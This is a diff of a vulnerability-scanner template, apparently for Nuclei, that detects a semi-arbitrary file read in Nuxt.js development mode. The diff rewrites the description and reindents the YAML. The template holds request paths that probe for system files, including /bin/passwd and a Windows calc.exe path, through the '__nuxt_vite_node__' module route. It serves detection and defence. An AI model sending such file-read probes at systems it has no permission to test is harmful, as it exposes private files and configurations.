@@ -4,11 +4,11 @@ info:
   name: Semi Arbitrary File Read in Dev Mode - Nuxt.js
   author: DhiyaneshDK
   severity: medium
-  description: Arbitrary File Read in Dev Mode in Nuxt.js
+  description: A Nuxt.js application is running in development mode, which allows unauthorized access to internal files. This could expose sensitive data or system configurations. The IT team or developers should ensure Nuxt.js applications are not publicly accessible in development mode and apply any available security updates.
   reference:
-    - https://huntr.dev/bounties/7840cd32-af15-40cb-a148-7ef3dff4a0c2/
-    - https://bryces.io/blog/nuxt3
-    - https://twitter.com/fofabot/status/1669339995780558849
+  - https://huntr.dev/bounties/7840cd32-af15-40cb-a148-7ef3dff4a0c2/
+  - https://bryces.io/blog/nuxt3
+  - https://twitter.com/fofabot/status/1669339995780558849
   classification:
     cpe: cpe:2.3:a:nuxt:framework:*:*:*:*:*:*:*:*
   metadata:
@@ -21,23 +21,23 @@ info:
   tags: huntr,lfi,nuxtjs,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/__nuxt_vite_node__/module//bin/passwd"
-      - "{{BaseURL}}/__nuxt_vite_node__/module/C:/Windows/System32/calc.exe"
+- method: GET
+  path:
+  - "{{BaseURL}}/__nuxt_vite_node__/module//bin/passwd"
+  - "{{BaseURL}}/__nuxt_vite_node__/module/C:/Windows/System32/calc.exe"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - '"plugin":'
-          - '"pluginCode":'
-          - '"id":'
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - '"plugin":'
+    - '"pluginCode":'
+    - '"id":'
+    condition: and
 
-      - type: word
-        part: header
-        words:
-          - "application/json"
+  - type: word
+    part: header
+    words:
+    - "application/json"
 # digest: 4a0a0047304502202f3e33a875096dd5cf67c31b3cc486f740f6a944533fe12cf130365175ef29430221009ccdb0bc8a3f794eac29ebc0012eb9253eb0300f4536c9887dedc8a8328cd1ea:922c64590222798bb761d5b6d8e72950
